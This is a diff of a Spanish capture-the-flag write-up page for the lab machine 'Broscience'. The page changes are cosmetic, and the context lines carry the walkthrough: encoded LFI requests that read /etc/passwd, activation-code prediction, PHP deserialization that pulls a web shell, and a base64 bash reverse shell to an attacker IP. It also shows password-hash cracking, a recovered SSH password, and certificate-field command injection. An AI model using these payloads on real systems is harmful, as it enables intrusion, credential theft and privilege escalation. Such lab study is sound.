@@ -69,7 +69,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -243,12 +243,12 @@
 <p>Realizamos un escaneo completo de puertos en busca de servicios expuestos:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p- --open -sS -vvv --min-rate <span style="color:#a5d6ff">5000</span> -n -Pn 10.129.228.129 -oG allPorts
 </span></span></code></pre></div><p>Obteniendo los siguientes puertos abiertos:</p>
-<img alt="Captura de Broscience Machine: Enumeración Nmap" width="289" height="68" decoding="async" src="/images/Pasted image 20260604174047.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración Nmap" width="289" height="68" decoding="async" src="/images/Pasted image 20260604174047.png">
 <p>A continuación, realizamos un escaneo de versiones y scripts sobre los puertos identificados:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p22,80,512,513,514 -sCV 10.129.228.129 -oN portServices
-</span></span></code></pre></div><img alt="Captura de Broscience Machine: Enumeración Nmap" width="729" height="378" loading="lazy" decoding="async" src="/images/Pasted image 20260604174155.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Broscience Machine: Enumeración Nmap" width="729" height="378" loading="lazy" decoding="async" src="/images/Pasted image 20260604174155.png">
 <p>Durante la enumeración se identifica el dominio <code>broscience.htb</code>, asociado al servicio web. Por ello, añadimos la entrada correspondiente en nuestro archivo <code>/etc/hosts</code>.</p>
-<img alt="Captura de Broscience Machine: Enumeración Nmap" width="382" height="60" loading="lazy" decoding="async" src="/images/Pasted image 20260604174319.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración Nmap" width="382" height="60" loading="lazy" decoding="async" src="/images/Pasted image 20260604174319.png">
 <h1 id="enumeración-http">
   Enumeración HTTP
   <a class="heading-link" href="#enumeraci%c3%b3n-http">
@@ -257,18 +257,18 @@
   </a>
 </h1>
 <p>Comenzamos la enumeración del servicio web. Al acceder a la aplicación observamos la siguiente página:</p>
-<img alt="Captura de Broscience Machine: Enumeración HTTP" width="1915" height="483" loading="lazy" decoding="async" src="/images/Pasted image 20260604174348.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="1915" height="483" loading="lazy" decoding="async" src="/images/Pasted image 20260604174348.png">
 <p>La aplicación dispone de una funcionalidad de inicio de sesión.</p>
-<img alt="Captura de Broscience Machine: Enumeración HTTP" width="863" height="329" loading="lazy" decoding="async" src="/images/Pasted image 20260604174641.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="863" height="329" loading="lazy" decoding="async" src="/images/Pasted image 20260604174641.png">
 <p>Además, permite el registro de nuevos usuarios y ofrece funcionalidades adicionales.</p>
-<img alt="Captura de Broscience Machine: Enumeración HTTP" width="869" height="366" loading="lazy" decoding="async" src="/images/Pasted image 20260604174657.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="869" height="366" loading="lazy" decoding="async" src="/images/Pasted image 20260604174657.png">
 <p>Analizando la estructura de la aplicación mediante <code>Burp Suite</code>, destaca especialmente el directorio <code>includes</code>.</p>
-<img alt="Captura de Broscience Machine: Enumeración HTTP" width="646" height="668" loading="lazy" decoding="async" src="/images/Pasted image 20260604174623.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="646" height="668" loading="lazy" decoding="async" src="/images/Pasted image 20260604174623.png">
 <p>El servidor web permite el listado de directorios en la ruta <code>/includes/</code>, exponiendo archivos internos como <code>db_connect.php</code>, <code>utils.php</code> y otros. Esta información facilita la enumeración de la aplicación y puede ayudar a identificar vectores de ataque adicionales.</p>
-<img alt="Captura de Broscience Machine: Enumeración HTTP" width="530" height="414" loading="lazy" decoding="async" src="/images/Pasted image 20260604175123.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="530" height="414" loading="lazy" decoding="async" src="/images/Pasted image 20260604175123.png">
 <p>Aunque los archivos PHP no exponen su código fuente debido a que son interpretados por el servidor, el archivo <code>img.php</code> genera mensajes de error que revelan información interna de la aplicación. Entre los datos filtrados se encuentra el parámetro <code>path</code>, utilizado por el script para procesar solicitudes.</p>
 <p>Esta divulgación de información puede resultar útil para identificar vulnerabilidades adicionales.</p>
-<img alt="Captura de Broscience Machine: Enumeración HTTP" width="583" height="141" loading="lazy" decoding="async" src="/images/Pasted image 20260604175345.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="583" height="141" loading="lazy" decoding="async" src="/images/Pasted image 20260604175345.png">
 <h1 id="explotando-lfi">
   Explotando LFI
   <a class="heading-link" href="#explotando-lfi">
@@ -278,11 +278,11 @@
 </h1>
 <p>Si realizamos la siguiente petición, la aplicación detecta el intento de acceso a archivos arbitrarios mediante un ataque de <code>LFI</code>:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s -k <span style="color:#a5d6ff">&#34;https://broscience.htb/includes/img.php?path=/etc/passwd&#34;</span>
-</span></span></code></pre></div><img alt="Captura de Broscience Machine: Explotando LFI" width="609" height="64" loading="lazy" decoding="async" src="/images/Pasted image 20260604182606.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Broscience Machine: Explotando LFI" width="609" height="64" loading="lazy" decoding="async" src="/images/Pasted image 20260604182606.png">
 <p>Para evadir esta validación, aplicamos una doble codificación URL (<code>double URL encoding</code>) a la ruta solicitada:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s -k <span style="color:#a5d6ff">&#34;https://broscience.htb/includes/img.php?path=%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%36%35%25%37%34%25%36%33%25%32%66%25%37%30%25%36%31%25%37%33%25%37%33%25%37%37%25%36%34&#34;</span>
 </span></span></code></pre></div><p>La técnica resulta efectiva, permitiendo la lectura arbitraria de archivos del sistema.</p>
-<img alt="Captura de Broscience Machine: Explotando LFI" width="726" height="693" loading="lazy" decoding="async" src="/images/Pasted image 20260604182753.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotando LFI" width="726" height="693" loading="lazy" decoding="async" src="/images/Pasted image 20260604182753.png">
 <p>Aprovechando esta vulnerabilidad, descargamos el archivo <code>utils.php</code> para analizar su código fuente:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s -k <span style="color:#a5d6ff">&#34;https://broscience.htb/includes/img.php?path=%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66%25%37%36%25%36%31%25%37%32%25%32%66%25%37%37%25%37%37%25%37%37%25%32%66%25%36%38%25%37%34%25%36%64%25%36%63%25%32%66%25%36%39%25%36%65%25%36%33%25%36%63%25%37%35%25%36%34%25%36%35%25%37%33%25%32%66%25%37%35%25%37%34%25%36%39%25%36%63%25%37%33%25%32%65%25%37%30%25%36%38%25%37%30&#34;</span> -o includes.php
 </span></span></code></pre></div><h1 id="generando-código-de-activación">
@@ -292,7 +292,7 @@
     <span class="sr-only">Link to heading</span>
   </a>
 </h1>
-<img alt="Captura de Broscience Machine: Generando código de activación" width="686" height="607" loading="lazy" decoding="async" src="/images/Pasted image 20260604185237.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando código de activación" width="686" height="607" loading="lazy" decoding="async" src="/images/Pasted image 20260604185237.png">
 <p>Tras revisar el código fuente, se identificó que los códigos de activación son generados mediante la función <code>generate_activation_code()</code>, la cual utiliza <code>rand()</code> para seleccionar 32 caracteres de forma pseudoaleatoria. Además, el generador es inicializado mediante <code>srand(time())</code>, utilizando como semilla la marca temporal actual del servidor.</p>
 <p>Debido a que la semilla depende únicamente del tiempo, es posible reproducir el proceso de generación si se conoce o se puede estimar el instante exacto en el que fue creado el código. Para validar esta hipótesis, se desarrolló un script en PHP que replica la lógica de la aplicación, utilizando como semilla el valor de la cabecera HTTP <code>Date</code> devuelta por el servidor.</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span>php <span style="color:#ff7b72;font-weight:bold">-</span>r <span style="color:#a5d6ff">&#39;function generate_activation_code() {              
@@ -309,16 +309,16 @@
 </span></span></span><span style="display:flex;"><span><span style="color:#a5d6ff">echo &#34;Código: &#34; . generate_activation_code() . &#34;\n&#34;;&#39;</span>
 </span></span></code></pre></div><p>Con esta información, registramos una nueva cuenta para estimar el instante exacto de generación del código de activación.</p>
 <p>Enviamos la siguiente petición:</p>
-<img alt="Captura de Broscience Machine: Generando código de activación" width="531" height="319" loading="lazy" decoding="async" src="/images/Pasted image 20260604191651.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando código de activación" width="531" height="319" loading="lazy" decoding="async" src="/images/Pasted image 20260604191651.png">
 <p>La respuesta del servidor indica que la cuenta ha sido creada correctamente e incluye la cabecera:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Date: Thu, 04 Jun 2026 23:16:32 GMT
-</span></span></code></pre></div><img alt="Captura de Broscience Machine: Generando código de activación" width="607" height="260" loading="lazy" decoding="async" src="/images/Pasted image 20260604191732.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Broscience Machine: Generando código de activación" width="607" height="260" loading="lazy" decoding="async" src="/images/Pasted image 20260604191732.png">
 <p>Utilizando esta marca temporal como semilla, reproducimos localmente el algoritmo y obtenemos el siguiente código de activación para la cuenta recién creada:</p>
-<img alt="Captura de Broscience Machine: Generando código de activación" width="838" height="312" loading="lazy" decoding="async" src="/images/Pasted image 20260604191844.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando código de activación" width="838" height="312" loading="lazy" decoding="async" src="/images/Pasted image 20260604191844.png">
 <p>Finalmente, enviamos el código generado al endpoint de activación:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>https://broscience.htb/activate.php?code<span style="color:#ff7b72;font-weight:bold">=</span>9R9DnjtpJLFdJ8QabMK4K2eRJ01eBvXD
 </span></span></code></pre></div><p>La activación se completa correctamente.</p>
-<img alt="Captura de Broscience Machine: Generando código de activación" width="808" height="162" loading="lazy" decoding="async" src="/images/Pasted image 20260604192014.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando código de activación" width="808" height="162" loading="lazy" decoding="async" src="/images/Pasted image 20260604192014.png">
 <h1 id="explotación-de-deserialización-insegura">
   Explotación de Deserialización Insegura
   <a class="heading-link" href="#explotaci%c3%b3n-de-deserializaci%c3%b3n-insegura">
@@ -327,7 +327,7 @@
   </a>
 </h1>
 <p>Tras iniciar sesión, la aplicación establece dos cookies. La más interesante es <code>user-prefs</code>.</p>
-<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="584" height="297" loading="lazy" decoding="async" src="/images/Pasted image 20260604203013.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="584" height="297" loading="lazy" decoding="async" src="/images/Pasted image 20260604203013.png">
 <p>Si recordamos el código presente en <code>utils.php</code>, la función <code>get_theme()</code> deserializa el contenido de la cookie <code>user-prefs</code> mediante <code>unserialize()</code>:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#79c0ff">$up</span> <span style="color:#ff7b72;font-weight:bold">=</span> unserialize(base64_decode(<span style="color:#79c0ff">$up_cookie</span>));
 </span></span></code></pre></div><p>Dado que el valor de esta cookie es completamente controlado por el usuario, un atacante puede suministrar objetos PHP arbitrarios durante el proceso de deserialización, dando lugar a una vulnerabilidad de <strong>PHP Object Injection</strong>.</p>
@@ -351,26 +351,26 @@
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#ff7b72">echo</span> base64_encode(serialize(<span style="color:#79c0ff">$obj</span>));
 </span></span></code></pre></div><p>Cuando la aplicación procesa la cookie y ejecuta <code>unserialize()</code>, PHP reconstruye el objeto <code>AvatarInterface</code> y ejecuta automáticamente su método mágico <code>__wakeup()</code>. Como consecuencia, se invoca la función <code>save()</code> utilizando valores completamente controlados por el atacante, desencadenando la acción definida por la cadena de deserialización.</p>
 <p>El script completo y su resultado se muestran a continuación:</p>
-<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="1723" height="282" loading="lazy" decoding="async" src="/images/Pasted image 20260604203550.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="1723" height="282" loading="lazy" decoding="async" src="/images/Pasted image 20260604203550.png">
 <p>A continuación, alojamos una web shell en nuestro equipo atacante con el nombre <code>shell.php</code>:</p>
-<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="481" height="80" loading="lazy" decoding="async" src="/images/Pasted image 20260604203626.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="481" height="80" loading="lazy" decoding="async" src="/images/Pasted image 20260604203626.png">
 <p>Posteriormente, iniciamos un servidor HTTP para que el sistema objetivo pueda descargar el archivo remoto.</p>
-<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="626" height="109" loading="lazy" decoding="async" src="/images/Pasted image 20260604203803.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="626" height="109" loading="lazy" decoding="async" src="/images/Pasted image 20260604203803.png">
 <p>Después, sustituimos el valor de la cookie <code>user-prefs</code> por la cadena serializada maliciosa:</p>
-<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="594" height="135" loading="lazy" decoding="async" src="/images/Pasted image 20260604203706.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="594" height="135" loading="lazy" decoding="async" src="/images/Pasted image 20260604203706.png">
 <p>Tras recargar la página, el servidor realiza una petición hacia nuestro equipo atacante.</p>
-<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="763" height="145" loading="lazy" decoding="async" src="/images/Pasted image 20260604203825.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="763" height="145" loading="lazy" decoding="async" src="/images/Pasted image 20260604203825.png">
 <p>Finalmente, accedemos al archivo generado en el servidor web:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s -k <span style="color:#a5d6ff">&#34;https://broscience.htb/shell.php?0=ls&#34;</span>
 </span></span></code></pre></div><p>Confirmando la obtención de ejecución remota de comandos (RCE):</p>
-<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="558" height="355" loading="lazy" decoding="async" src="/images/Pasted image 20260604203918.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="558" height="355" loading="lazy" decoding="async" src="/images/Pasted image 20260604203918.png">
 <p>Para obtener una shell interactiva, nos ponemos en escucha con <code>penelope</code> en el puerto <code>4455</code>:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>penelope -p <span style="color:#a5d6ff">4455</span>
-</span></span></code></pre></div><img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="1187" height="151" loading="lazy" decoding="async" src="/images/Pasted image 20260604204913.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="1187" height="151" loading="lazy" decoding="async" src="/images/Pasted image 20260604204913.png">
 <p>A continuación, ejecutamos el siguiente comando a través de la web shell para obtener una reverse shell:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s -k <span style="color:#a5d6ff">&#34;https://broscience.htb/shell.php?0=printf+KGJhc2ggPiYgL2Rldi90Y3AvMTAuMTAuMTQuMTQ2LzQ0NTUgMD4mMSkgJg==|base64+-d|bash&#34;</span>
 </span></span></code></pre></div><p>Como resultado, obtenemos una shell interactiva como el usuario <code>www-data</code>.</p>
-<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="1159" height="148" loading="lazy" decoding="async" src="/images/Pasted image 20260604205005.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="1159" height="148" loading="lazy" decoding="async" src="/images/Pasted image 20260604205005.png">
 <h1 id="movimiento-lateral">
   Movimiento lateral
   <a class="heading-link" href="#movimiento-lateral">
@@ -379,39 +379,39 @@
   </a>
 </h1>
 <p>Al revisar el archivo <code>/var/www/html/includes/db_connect.php</code>, encontramos información sensible, incluyendo credenciales de acceso a la base de datos y el valor de la <code>salt</code> utilizada por la aplicación.</p>
-<img alt="Captura de Broscience Machine: Movimiento lateral" width="1131" height="298" loading="lazy" decoding="async" src="/images/Pasted image 20260604210730.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="1131" height="298" loading="lazy" decoding="async" src="/images/Pasted image 20260604210730.png">
 <p>Con esta información podemos conectarnos a la base de datos PostgreSQL mediante las credenciales recuperadas:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>psql -h localhost -p <span style="color:#a5d6ff">5432</span> --username<span style="color:#ff7b72;font-weight:bold">=</span>dbuser -W broscience
-</span></span></code></pre></div><img alt="Captura de Broscience Machine: Movimiento lateral" width="1033" height="108" loading="lazy" decoding="async" src="/images/Pasted image 20260604211228.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Broscience Machine: Movimiento lateral" width="1033" height="108" loading="lazy" decoding="async" src="/images/Pasted image 20260604211228.png">
 <p>Una vez dentro de la base de datos, podemos listar las tablas existentes utilizando el siguiente comando:</p>
 <pre tabindex="0"><code class="language-psql" data-lang="psql">\dt
-</code></pre><img alt="Captura de Broscience Machine: Movimiento lateral" width="422" height="183" loading="lazy" decoding="async" src="/images/Pasted image 20260604211528.png" style="width:100%; height:auto; display:block; margin:auto;">
+</code></pre><img alt="Captura de Broscience Machine: Movimiento lateral" width="422" height="183" loading="lazy" decoding="async" src="/images/Pasted image 20260604211528.png">
 <p>Entre las tablas identificadas destaca <code>users</code>, por lo que procedemos a examinar su estructura:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#79c0ff">\d</span> users
 </span></span></code></pre></div><p>Observamos que contiene, entre otras, las columnas <code>username</code> y <code>password</code>.</p>
-<img alt="Captura de Broscience Machine: Movimiento lateral" width="989" height="264" loading="lazy" decoding="async" src="/images/Pasted image 20260604211545.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="989" height="264" loading="lazy" decoding="async" src="/images/Pasted image 20260604211545.png">
 <p>Para recuperar los datos almacenados en dichas columnas ejecutamos la siguiente consulta:</p>
 <pre tabindex="0"><code class="language-psql" data-lang="psql">select username,password from users;
-</code></pre><img alt="Captura de Broscience Machine: Movimiento lateral" width="547" height="203" loading="lazy" decoding="async" src="/images/Pasted image 20260604211651.png" style="width:100%; height:auto; display:block; margin:auto;">
+</code></pre><img alt="Captura de Broscience Machine: Movimiento lateral" width="547" height="203" loading="lazy" decoding="async" src="/images/Pasted image 20260604211651.png">
 <p>La consulta devuelve los hashes de las contraseñas de los usuarios registrados. Exportamos esta información a nuestra máquina local para intentar descifrarlos, teniendo en cuenta que la aplicación utiliza la <code>salt</code>:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>NaCl
 </span></span></code></pre></div><p>Para que <code>John</code> interprete correctamente el formato utilizado por la aplicación, almacenamos los hashes con la siguiente estructura:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>usuario:$dynamic_4$hash_en_md5$salt
 </span></span></code></pre></div><p>El archivo final queda de la siguiente manera:</p>
-<img alt="Captura de Broscience Machine: Movimiento lateral" width="646" height="166" loading="lazy" decoding="async" src="/images/Pasted image 20260604212334.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="646" height="166" loading="lazy" decoding="async" src="/images/Pasted image 20260604212334.png">
 <p>A continuación, ejecutamos <code>John the Ripper</code> utilizando el formato adecuado:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>john --format<span style="color:#ff7b72;font-weight:bold">=</span>dynamic_4 --wordlist<span style="color:#ff7b72;font-weight:bold">=</span>/usr/share/wordlists/rockyou.txt hashes.txt
 </span></span></code></pre></div><p>Obteniendo las contraseñas de tres usuarios:</p>
-<img alt="Captura de Broscience Machine: Movimiento lateral" width="1028" height="293" loading="lazy" decoding="async" src="/images/Pasted image 20260604212412.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="1028" height="293" loading="lazy" decoding="async" src="/images/Pasted image 20260604212412.png">
 <p>Al enumerar los usuarios existentes en el sistema observamos que existe la cuenta <code>bill</code>.</p>
-<img alt="Captura de Broscience Machine: Movimiento lateral" width="777" height="127" loading="lazy" decoding="async" src="/images/Pasted image 20260604212455.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="777" height="127" loading="lazy" decoding="async" src="/images/Pasted image 20260604212455.png">
 <p>Probamos las credenciales recuperadas mediante <code>SSH</code>:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>bill : iluvhorsesandgym
 </span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh bill@broscience.htb
 </span></span></code></pre></div><p>La autenticación es exitosa y obtenemos acceso al sistema como el usuario <code>bill</code>.</p>
-<img alt="Captura de Broscience Machine: Movimiento lateral" width="800" height="341" loading="lazy" decoding="async" src="/images/Pasted image 20260604212621.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="800" height="341" loading="lazy" decoding="async" src="/images/Pasted image 20260604212621.png">
 <p>Con acceso a la cuenta de <code>bill</code>, ya es posible recuperar la flag de usuario:</p>
-<img alt="Captura de Broscience Machine: Movimiento lateral" width="333" height="73" loading="lazy" decoding="async" src="/images/Pasted image 20260604213706.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="333" height="73" loading="lazy" decoding="async" src="/images/Pasted image 20260604213706.png">
 <h1 id="escalada-de-privilegios">
   Escalada de privilegios
   <a class="heading-link" href="#escalada-de-privilegios">
@@ -421,7 +421,7 @@
 </h1>
 <p>Utilizamos <code>pspy</code> para monitorizar los procesos ejecutados en la máquina objetivo.</p>
 <p>Tras observar el sistema durante algunos minutos, identificamos un proceso que se ejecuta periódicamente:</p>
-<img alt="Captura de Broscience Machine: Escalada de privilegios" width="925" height="131" loading="lazy" decoding="async" src="/images/Pasted image 20260605150409.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Escalada de privilegios" width="925" height="131" loading="lazy" decoding="async" src="/images/Pasted image 20260605150409.png">
 <p>El comando ejecutado es el siguiente:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/bin/bash -c /opt/renew_cert.sh /home/bill/Certs/broscience.crt
 </span></span></code></pre></div><p>Analizando el contenido de <code>renew_cert.sh</code>, encontramos el siguiente código:</p>
@@ -499,19 +499,19 @@
 </h2>
 <p>El certificado procesado periódicamente por el script corresponde a:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/home/bill/Certs/broscience.crt
-</span></span></code></pre></div><img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="1019" height="69" loading="lazy" decoding="async" src="/images/Pasted image 20260605152843.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="1019" height="69" loading="lazy" decoding="async" src="/images/Pasted image 20260605152843.png">
 <p>Como el usuario <code>bill</code> posee permisos de escritura sobre dicho directorio, podemos reemplazar el certificado legítimo por uno controlado por nosotros:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>openssl req -x509 -sha256 -nodes -days <span style="color:#a5d6ff">1</span> -newkey rsa:4096 -keyout /dev/null -out broscience.crt
 </span></span></code></pre></div><p>El campo relevante para la explotación es <code>Common Name (CN)</code>. Por tanto, introducimos nuestra carga útil en dicho campo. En este caso utilizaremos:</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod u+s /bin/bash
